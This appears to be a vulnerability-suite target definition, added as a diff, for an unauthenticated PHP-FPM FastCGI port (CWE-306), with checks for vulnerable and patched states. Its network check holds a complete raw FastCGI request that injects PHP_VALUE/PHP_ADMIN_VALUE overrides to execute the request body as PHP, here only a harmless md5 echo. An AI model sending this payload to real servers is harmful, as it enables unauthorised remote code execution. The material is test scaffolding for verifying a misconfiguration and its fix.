@@ -1,0 +1,91 @@
+apiVersion: vulnsuite/v1
+kind: Target
+metadata:
+  id: php-fpm-fastcgi-unauthenticated-access
+  summary: >-
+    PHP-FPM speaks FastCGI, a protocol with no authentication in which the
+    client (normally the web server) names the script to run and may pass
+    PHP_VALUE / PHP_ADMIN_VALUE ini overrides. A pool that listens on a
+    routable TCP address without listen.allowed_clients, as the official
+    php-fpm container image does on 9000/tcp, therefore lets anyone who can
+    reach the port run PHP code: a request for any existing .php file with
+    auto_prepend_file=php://input and allow_url_include=On executes its own
+    body (CWE-306). Verified by a FastCGI request whose body evaluates a
+    harmless expression in an FPM worker.
+  vuln_refs: [VS-MISCONF-PHP-FPM-FASTCGI-UNAUTH]
+  cwe: [CWE-306]
+  severity: critical
+  class: [misconfig]
+  tags: [php, php-fpm, nginx, runtime, fastcgi, rce, unauth, misconfiguration, config-axis]
+  references:
+    - https://www.php.net/manual/en/install.fpm.configuration.php#listen-allowed-clients
+    - https://www.php.net/manual/en/install.fpm.configuration.php#listen
+    - https://fastcgi-archives.github.io/FastCGI_Specification.html
+    - https://github.com/vulhub/vulhub/tree/master/php/fpm
+    - https://cwe.mitre.org/data/definitions/306.html
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: custom-only
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: build
+  context: build
+  dockerfile: Dockerfile
+
+service:
+  ports:
+    - { container: 80, protocol: http }
+    - { container: 9000, protocol: tcp, publish: true }
+  healthcheck:
+    http: { path: /index.php, status: 200 }
+    timeout: 90s
+
+states:
+  vulnerable:
+    verify:
+      - http:
+          method: GET
+          path: "/index.php"
+          status: 200
+          body_matches: '^vs-site-ok sapi=fpm-fcgi include=0 prepend=\[\]\n$'
+      - net:
+          port: 9000
+          timeout: 10
+          steps:
+            - send: "\x01\x01\x00\x01\x00\x08\x00\x00\x00\x01\x00\x00\x00\x00\x00\x00\x01\x04\x00\x01\x00j\x00\x00\x0f\x1bSCRIPT_FILENAME/usr/local/lib/php/PEAR.php\x0e\x04REQUEST_METHODPOST\x0c\x0aCONTENT_TYPEtext/plain\x0e\x02CONTENT_LENGTH81\x01\x04\x00\x01\x00Q\x00\x00\x09\x1fPHP_VALUEauto_prepend_file = php://input\x0f\x16PHP_ADMIN_VALUEallow_url_include = On\x01\x04\x00\x01\x00\x00\x00\x00\x01\x05\x00\x01\x00Q\x00\x00<?php echo \"vs-fcgi:\" . md5(\"vs-fpm-\" . (7 * 191)) . \":\" . php_sapi_name(); exit;\x01\x05\x00\x01\x00\x00\x00\x00"
+              expect: 'X-Powered-By: PHP/8\.4\.29\r\n[\s\S]*\r\n\r\nvs-fcgi:7cd165cad2853d899140eb777210e2f8:fpm-fcgi'
+      - exec:
+          run: "php -n /opt/vs/fcgi_probe.php"
+          expect_exit: 0
+          stdout_matches: '^routable: connect=accepted reply=fastcgi end-request=yes eval=7cd165cad2853d899140eb777210e2f8:fpm-fcgi\nloopback: connect=accepted reply=fastcgi end-request=yes eval=7cd165cad2853d899140eb777210e2f8:fpm-fcgi\n$'
+          timeout: 30
+  patched:
+    overlay:
+      - { src: files/patched/fpm-pool.conf, dest: fpm-pool.conf }
+    verify:
+      - http:
+          method: GET
+          path: "/index.php"
+          status: 200
+          body_matches: '^vs-site-ok sapi=fpm-fcgi include=0 prepend=\[\]\n$'
+      - net:
+          port: 9000
+          timeout: 10
+          steps:
+            - send: "\x01\x01\x00\x01\x00\x08\x00\x00\x00\x01\x00\x00\x00\x00\x00\x00\x01\x04\x00\x01\x00j\x00\x00\x0f\x1bSCRIPT_FILENAME/usr/local/lib/php/PEAR.php\x0e\x04REQUEST_METHODPOST\x0c\x0aCONTENT_TYPEtext/plain\x0e\x02CONTENT_LENGTH81\x01\x04\x00\x01\x00Q\x00\x00\x09\x1fPHP_VALUEauto_prepend_file = php://input\x0f\x16PHP_ADMIN_VALUEallow_url_include = On\x01\x04\x00\x01\x00\x00\x00\x00\x01\x05\x00\x01\x00Q\x00\x00<?php echo \"vs-fcgi:\" . md5(\"vs-fpm-\" . (7 * 191)) . \":\" . php_sapi_name(); exit;\x01\x05\x00\x01\x00\x00\x00\x00"
+              expect_absent: '[\s\S]'
+      - exec:
+          run: "php -n /opt/vs/fcgi_probe.php"
+          expect_exit: 0
+          stdout_matches: '^routable: connect=accepted reply=none\nloopback: connect=accepted reply=fastcgi end-request=yes eval=7cd165cad2853d899140eb777210e2f8:fpm-fcgi\n$'
+          timeout: 30
+      - exec:
+          run: "php-fpm -tt 2>&1"
+          expect_exit: 0
+          stdout_matches: 'listen = 9000\n[\s\S]*listen\.allowed_clients = 127\.0\.0\.1\n'
